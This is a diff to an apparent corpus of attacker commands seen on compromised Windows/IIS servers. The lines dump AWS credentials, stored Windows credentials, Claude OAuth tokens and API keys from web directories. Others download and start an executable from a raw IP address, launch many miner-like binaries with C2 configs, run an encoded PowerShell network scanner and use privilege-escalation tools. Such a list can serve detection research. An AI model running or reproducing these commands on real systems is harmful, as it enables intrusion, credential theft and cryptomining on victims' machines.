@@ -13,6 +13,7 @@ taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&
 (type %APP_POOL_CONFIG%) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+del /q C:/ProgramData/wuauclt.tmp 2>NUL & powershell -nop -c "echo 1" > C:/ProgramData/wuauclt.tmp 2>&1
 (cmdkey /list) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "AIza GOCSPX apiKey apikey" C:\inetpub\*.htm C:\inetpub\*.html C:\inetpub\*.aspx) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "AIza GOCSPX sk- gsk_ xai-" C:\inetpub\*.js C:\inetpub\*.map) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
@@ -21,7 +22,6 @@ taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-del /q C:/ProgramData/wuauclt.tmp 2>NUL & powershell -nop -c "echo 1" > C:/ProgramData/wuauclt.tmp 2>&1
 (for /d %d in (C:\Users\*) do @findstr /i "accessToken refreshToken claudeAiOauth" "%d\.claude\.credentials.json" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\Microsoft.NET\Framework64\v4.0.30319\Config\web.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type C:\Windows\System32\inetsrv\config\applicationHost.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
@@ -1278,6 +1278,7 @@ C:\Windows\Temp\EfsPotato.exe "cmd /c C:\Windows\Temp\lpe_exec_argus-agent-x64.b
 C:\Windows\Temp\PrintSpoofer64.exe -c "cmd /c C:\Windows\Temp\lpe_exec_argus-agent-x64.bat"
 C:\Windows\Temp\SweetPotato.exe -p cmd.exe -a "/c C:\Windows\Temp\lpe_exec_argus-agent-x64.bat"
 C:\Windows\Temp\natadm.exe
+arp -a
 cd /d "%TEMP%" & start "" /b "%TEMP%\w05f02.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w06466.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w07602.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -8260,6 +8261,7 @@ powershell -NoProfile -File C:\Windows\Temp\e.ps1
 powershell -c "iwr -uri http://45.86.69.110/ghost_pool.exe -outfile c:\programdata\svc-update.exe"; whoami
 powershell -c "start-process c:\programdata\svc-update.exe"; whoami
 powershell -nop -Command "Write-Output Z3; (New-Object Net.Sockets.TcpClient('160.119.71.49',443)).Connected; (New-Object Net.Sockets.TcpClient('160.119.71.49',18129)).Connected"
+powershell -nop -Enc JABjAHMAPQBAACgAKQA7AGYAbwByAGUAYQBjAGgAKAAkAGkAcAAgAGkAbgAgACcAMQAwAC4AMQAwADYALgAxADEALgA1ADAALAAxADAALgAxADAANgAuADEAMQAuADUAMgAsADEAMAAuADEAMAA2AC4AMQAxAC4ANQAzACwAMQAwAC4AMQAwADYALgAxADEALgA1ADYAJwAuAFMAcABsAGkAdAAoACcALAAnACkAKQB7AHQAcgB5AHsAJABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AUwBvAGMAawBlAHQAcwAuAFQAYwBwAEMAbABpAGUAbgB0ADsAJABjAC4ATgBvAEQAZQBsAGEAeQA9ACQAdAByAHUAZQA7ACQAYQA9ACQAYwAuAEIAZQBnAGkAbgBDAG8AbgBuAGUAYwB0ACgAJABpAHAALAA4ADAALAAkAG4AdQBsAGwALAAkAG4AdQBsAGwAKQA7ACQAYwBzACsAPQAsAEAAKAAkAGMALAAkAGEALAAkAGkAcAApAH0AYwBhAHQAYwBoAHsAfQB9ADsAUwB0AGEAcgB0AC0AUwBsAGUAZQBwACAALQBNAGkAbABsAGkAcwBlAGMAbwBuAGQAcwAgADUAMAAwADsAJAB3AD0AQAAoACkAOwBmAG8AcgBlAGEAYwBoACgAJAB4ACAAaQBuACAAJABjAHMAKQB7ACQAbwBrAD0AJABmAGEAbABzAGUAOwB0AHIAeQB7AGkAZgAoACQAeABbADEAXQAuAEkAcwBDAG8AbQBwAGwAZQB0AGUAZAApAHsAJAB4AFsAMABdAC4ARQBuAGQAQwBvAG4AbgBlAGMAdAAoACQAeABbADEAXQApADsAaQBmACgAJAB4AFsAMABdAC4AQwBvAG4AbgBlAGMAdABlAGQAKQB7ACQAbwBrAD0AJAB0AHIAdQBlAH0AfQB9AGMAYQB0AGMAaAB7AH0AOwBpAGYAKAAkAG8AawApAHsAdAByAHkAewAkAHMAPQAkAHgAWwAwAF0ALgBHAGUAdABTAHQAcgBlAGEAbQAoACkAOwAkAGIAPQBbAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAQQBTAEMASQBJAC4ARwBlAHQAQgB5AHQAZQBzACgAJwBHAEUAVAAgAC8AIABIAFQAVABQAC8AMQAuADAAJwArAFsAYwBoAGEAcgBdADEAMwArAFsAYwBoAGEAcgBdADEAMAArACcASABvAHMAdAA6ACAAJwArACQAeABbADIAXQArAFsAYwBoAGEAcgBdADEAMwArAFsAYwBoAGEAcgBdADEAMAArAFsAYwBoAGEAcgBdADEAMwArAFsAYwBoAGEAcgBdADEAMAApADsAJABzAC4AVwByAGkAdABlACgAJABiACwAMAAsACQAYgAuAEwAZQBuAGcAdABoACkAOwAkAHcAKwA9ACwAQAAoACQAeABbADAAXQAsACQAcwAsACQAeABbADIAXQApAH0AYwBhAHQAYwBoAHsAfQB9ADsAaQBmACgALQBuAG8AdAAgACQAbwBrACkAewB0AHIAeQB7ACQAeABbADAAXQAuAEMAbABvAHMAZQAoACkAfQBjAGEAdABjAGgAewB9AH0AfQA7AFMAdABhAHIAdAAtAFMAbABlAGUAcAAgAC0ATQBpAGwAbABpAHMAZQBjAG8AbgBkAHMAIAA5ADUAMAA7ACQAbwB1AHQAPQBAACgAKQA7AGYAbwByAGUAYQBjAGgAKAAkAGUAIABpAG4AIAAkAHcAKQB7AHQAcgB5AHsAJABhAHYAPQAkAGUAWwAwAF0ALgBBAHYAYQBpAGwAYQBiAGwAZQA7AGkAZgAoACQAYQB2ACAALQBnAHQAIAAwACkAewAkAG4APQBbAE0AYQB0AGgAXQA6ADoATQBpAG4AKAAyADUANgAsACQAYQB2ACkAOwAkAGIAZgA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABiAHkAdABlAFsAXQAgACQAbgA7ACQAcgBkAD0AJABlAFsAMQBdAC4AUgBlAGEAZAAoACQAYgBmACwAMAAsACQAbgApADsAJAB0AD0AWwBUAGUAeAB0AC4ARQBuAGMAbwBkAGkAbgBnAF0AOgA6AEEAUwBDAEkASQAuAEcAZQB0AFMAdAByAGkAbgBnACgAJABiAGYALAAwACwAJAByAGQAKQA7ACQAbQA9AFsAcgBlAGcAZQB4AF0AOgA6AE0AYQB0AGMAaAAoACQAdAAsACcASABUAFQAUAAvADEAXAAuAFsAMAAxAF0AXABzACsAKABcAGQAewAzAH0AKQAnACkAOwBpAGYAKAAkAG0ALgBTAHUAYwBjAGUAcwBzACkAewAkAG8AdQB0ACsAPQAoACQAZQBbADIAXQArACcAOgAnACsAJABtAC4ARwByAG8AdQBwAHMAWwAxAF0ALgBW
 powershell -nop -ExecutionPolicy Bypass -File C:\inetpub\wwwroot\z10.ps1
 powershell -nop -ExecutionPolicy Bypass -File C:\inetpub\wwwroot\z11.ps1
 powershell -nop -ExecutionPolicy Bypass -File C:\inetpub\wwwroot\z2.ps1
@@ -8748,6 +8750,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w57ef0.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w584db.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5a2d4.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5a678.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5ac16.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5ac9f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5c0ab.cmd"
@@ -8778,6 +8781,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w721f6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w728cb.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w730df.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w7325f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w734a5.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w75102.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w76079.cmd"
@@ -8870,6 +8874,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb7513.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb7a47.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb7d68.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb80e4.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb9060.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb93f6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb9786.cmd"
@@ -8920,6 +8925,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd350b.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd37d6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd3d18.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd44ad.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd5289.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd5420.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd5a33.cmd"
@@ -9450,7 +9456,6 @@ C:\inetpub\wwwroot\gp16.exe -cmd whoami
 C:\inetpub\wwwroot\mn.exe
 C:\inetpub\wwwroot\web.config
 C:inetpubwwwrootgp16.exe -h
-arp -a
 attrib C:\inetpub\wwwroot\web.config
 c:\windows\system32\arp.exe -a
 c:\windows\system32\ipconfig.exe /all
@@ -9676,6 +9681,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w57ef0.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w584db.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5976f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5a2d4.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w5a678.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5ac16.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5ac9f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5c0ab.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9726,6 +9732,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w721f6.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w72329.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w728cb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w730df.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w7325f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w734a5.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w73744.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w75102.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9859,6 +9866,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\wb7513.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb7a1b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb7a47.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb7d68.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wb80e4.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb9060.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb93f6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb9786.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9921,6 +9929,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\wd350b.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd37d6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd3d18.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd406b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wd44ad.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd5289.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd5420.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd589d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -11858,6 +11867,7 @@ echo T739909> C:/ProgramData/wuauclt.tmp
 echo T757943> C:/ProgramData/wuauclt.tmp
 echo T761549> C:/ProgramData/wuauclt.tmp
 echo T780465> C:/ProgramData/wuauclt.tmp
+echo T784070> C:/ProgramData/wuauclt.tmp
 echo TEST123
 echo TEST123>C:\Windows\Temp\t.txt
 echo TInDSInPD07yhcBBi0AIRYtADA9I8onC99KA5mAPhBYBAABEOcZ8ecdDDP////9EjWb/hfYPjm4BAAAx9kGDxAHrKWYPH0QAAEhjQyRmQYkMQEiJwkiDxgFEieCDwgEp8IlTJIXAD46VAAAAD7cMd2aFyQ+EiAAAAItDCPbEQHUIi1MkOVMofsxMiwP2xCB0uEyJwujQWQAAi1Mk67cPHwBBKfBEiUMM9sQED4XIAAAAQYP
@@ -13462,6 +13472,8 @@ taskkill /F /PID 12424 >nul 2>&1
 taskkill /F /PID 12432 >nul 2>&1
 taskkill /F /PID 12468 >nul 2>&1
 taskkill /F /PID 12476 >nul 2>&1
+taskkill /F /PID 12492 >nul 2>&1
+taskkill /F /PID 12496 /PID 5720 >nul 2>&1
 taskkill /F /PID 12508 >nul 2>&1
 taskkill /F /PID 12516 /PID 11188 >nul 2>&1
 taskkill /F /PID 12540 >nul 2>&1
@@ -13514,6 +13526,7 @@ taskkill /F /PID 5572 >nul 2>&1
 taskkill /F /PID 5584 >nul 2>&1
 taskkill /F /PID 5596 >nul 2>&1
 taskkill /F /PID 5612 /PID 7036 >nul 2>&1
+taskkill /F /PID 5612 >nul 2>&1
 taskkill /F /PID 5616 >nul 2>&1
 taskkill /F /PID 5644 >nul 2>&1
 taskkill /F /PID 5656 >nul 2>&1
@@ -13599,6 +13612,7 @@ taskkill /F /PID 7204 /PID 7524 >nul 2>&1
 taskkill /F /PID 7224 /PID 9140 >nul 2>&1
 taskkill /F /PID 7252 >nul 2>&1
 taskkill /F /PID 7260 >nul 2>&1
+taskkill /F /PID 7264 >nul 2>&1
 taskkill /F /PID 7268 /PID 11880 >nul 2>&1
 taskkill /F /PID 7268 >nul 2>&1
 taskkill /F /PID 7304 >nul 2>&1
